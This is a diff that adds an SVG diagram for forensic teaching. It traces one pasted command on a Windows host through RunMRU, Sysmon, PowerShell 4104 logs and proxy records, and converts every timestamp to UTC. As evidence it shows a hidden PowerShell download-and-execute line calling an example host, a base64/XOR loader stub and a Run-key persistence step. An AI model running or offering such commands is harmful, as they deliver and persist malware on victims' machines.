@@ -1,0 +1,90 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 960 560" role="img" aria-label="One paste recorded in four places on host KADE-BALIE1: RunMRU in the user's hive with MRUList and LastWrite, the Sysmon process chain from explorer.exe, three PowerShell 4104 script blocks from one process with the loader at Warning level, and the proxy's fetches in local time, all converted to one UTC minute.">
+  <title>One paste, four records: RunMRU, Sysmon, PowerShell 4104 and the proxy</title>
+  <defs>
+    <style>
+      .bg    { fill: #0b0f1e; }
+      .panel { fill: #0a1020; stroke: #1e2d4a; stroke-width: 1; }
+      .card  { fill: #0f1a30; stroke: #2b3b5c; stroke-width: 1; }
+      .warnc { fill: #231d0c; stroke: #fbbf24; stroke-width: 1; }
+      .ui    { font-family: ui-sans-serif, system-ui, -apple-system, Segoe UI, sans-serif; }
+      .mono  { font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; font-size: 11px; }
+      .head  { fill: #cbd5e1; font-size: 12px; font-weight: 700; letter-spacing: .12em; }
+      .col   { fill: #64748b; font-size: 10px; font-weight: 600; letter-spacing: .08em; }
+      .key   { fill: #7dd3fc; }
+      .val   { fill: #e2e8f0; }
+      .dim   { fill: #64748b; }
+      .bad   { fill: #f87171; }
+      .warn  { fill: #fbbf24; }
+      .ok    { fill: #86efac; }
+      .note  { fill: #94a3b8; font-size: 11px; }
+      .cap   { fill: #64748b; font-size: 10px; font-style: italic; }
+      .flow  { stroke: #22d3ee; stroke-width: 1.3; fill: none; }
+    </style>
+    <marker id="a2" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+      <path d="M0,0 L10,5 L0,10 z" fill="#22d3ee"/>
+    </marker>
+  </defs>
+
+  <rect class="bg" width="960" height="560"/>
+  <text class="ui head" x="24" y="30">ONE PASTE, FOUR RECORDS (KADE-BALIE1, ALL TIMES TO UTC)</text>
+
+  <!-- registry -->
+  <rect class="panel" x="24" y="46" width="444" height="214" rx="6"/>
+  <text class="ui col" x="40" y="68">REGISTRY: NTUSER.DAT  (rip -p runmru)</text>
+  <text class="mono dim" x="40" y="92">Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU</text>
+  <text class="mono val" x="40" y="114">LastWrite Time <tspan class="ok">2026-10-16 12:03:12Z</tspan></text>
+  <text class="mono val" x="40" y="136">MRUList = <tspan class="warn">b</tspan>ca</text>
+  <text class="mono val" x="40" y="158">a   mspaint\1</text>
+  <text class="mono bad" x="40" y="180">b   powershell -w h -c "iex (irm '...')" # OK\1</text>
+  <text class="mono val" x="40" y="202">c   \\KADE-NAS\scans\1</text>
+  <path class="flow" d="M118,130 C150,118 180,112 200,112" marker-end="url(#a2)"/>
+  <text class="ui note" x="40" y="230">First letter of MRUList = run at LastWrite. Letters are not time.</text>
+  <text class="ui note" x="40" y="246">\1 is Explorer's marker. Explorer's address bar goes to TypedPaths.</text>
+
+  <!-- sysmon -->
+  <rect class="panel" x="492" y="46" width="444" height="214" rx="6"/>
+  <text class="ui col" x="508" y="68">SYSMON 1: THE CHAIN, BY ProcessGuid</text>
+  <text class="mono val" x="508" y="94">explorer.exe</text>
+  <text class="mono dim" x="600" y="94">user's shell, owns the Run box</text>
+  <line class="flow" x1="520" y1="100" x2="520" y2="118"/>
+  <line class="flow" x1="520" y1="118" x2="538" y2="118" marker-end="url(#a2)"/>
+  <text class="mono bad" x="544" y="122">"C:\WINDOWS\...\PowerShell.exe" -w h -c "iex ..."</text>
+  <text class="mono dim" x="544" y="138">PID 5120, UtcTime 2026-10-16 12:03:12.402</text>
+  <line class="flow" x1="560" y1="144" x2="560" y2="162"/>
+  <line class="flow" x1="560" y1="162" x2="578" y2="162" marker-end="url(#a2)"/>
+  <text class="mono val" x="584" y="166">conhost.exe  (every console program)</text>
+  <line class="flow" x1="560" y1="170" x2="560" y2="188"/>
+  <line class="flow" x1="560" y1="188" x2="578" y2="188" marker-end="url(#a2)"/>
+  <text class="mono val" x="584" y="192">the program block 3 downloaded</text>
+  <text class="ui note" x="508" y="230">Sysmon records the full path Explorer resolved;</text>
+  <text class="ui note" x="508" y="246">RunMRU keeps the text exactly as pasted.</text>
+
+  <!-- 4104 -->
+  <rect class="panel" x="24" y="276" width="444" height="236" rx="6"/>
+  <text class="ui col" x="40" y="298">POWERSHELL/OPERATIONAL 4104: EVERY LAYER, DECODED</text>
+  <rect class="card" x="40" y="310" width="412" height="50" rx="4"/>
+  <text class="mono val" x="52" y="330">block 1  Level 5  ProcessID 5120  Path ""</text>
+  <text class="mono dim" x="52" y="348">iex (irm 'https://cfg.formcheck.example/s')</text>
+  <rect class="warnc" x="40" y="368" width="412" height="50" rx="4"/>
+  <text class="mono warn" x="52" y="388">block 2  Level 3 (Warning)  ProcessID 5120</text>
+  <text class="mono dim" x="52" y="406">[Convert]::FromBase64String('...') -bxor $k</text>
+  <rect class="card" x="40" y="426" width="412" height="50" rx="4"/>
+  <text class="mono val" x="52" y="446">block 3  Level 5  ProcessID 5120</text>
+  <text class="mono dim" x="52" y="464">Invoke-WebRequest ... ; Set-ItemProperty ...\Run</text>
+  <text class="ui note" x="40" y="496">decode 'from-base64 | xor KEY' on block 2 must equal block 3.</text>
+
+  <!-- proxy -->
+  <rect class="panel" x="492" y="276" width="444" height="236" rx="6"/>
+  <text class="ui col" x="508" y="298">PROXY (SQUID, COMBINED): LOCAL TIME, +0200</text>
+  <text class="mono val" x="508" y="324">[16/Oct/2026:14:02:11 +0200] GET .../r/fc.js</text>
+  <text class="mono dim" x="508" y="340">  Referer https://kade-tandarts.example/  Edg/142</text>
+  <text class="mono val" x="508" y="366">[16/Oct/2026:14:03:14 +0200] GET .../s</text>
+  <text class="mono warn" x="508" y="382">  WindowsPowerShell/5.1.19041.6216  no Referer</text>
+  <text class="mono val" x="508" y="408">[16/Oct/2026:14:03:16 +0200] GET .../p.bin</text>
+  <text class="mono dim" x="508" y="424">  CONNECT 203.0.113.9:443 logged just before</text>
+  <text class="ui note" x="508" y="456">14:03:14 +0200 is 12:03:14 UTC: two seconds after</text>
+  <text class="ui note" x="508" y="472">the RunMRU LastWrite and the Sysmon process start.</text>
+
+  <rect class="card" x="24" y="524" width="912" height="26" rx="4"/>
+  <text class="ui val" x="40" y="541" font-size="11.5">One minute, three clocks: registry 12:03:12Z, Sysmon 12:03:12.402, proxy 14:03:14 +0200. Write them all in UTC.</text>
+</svg>
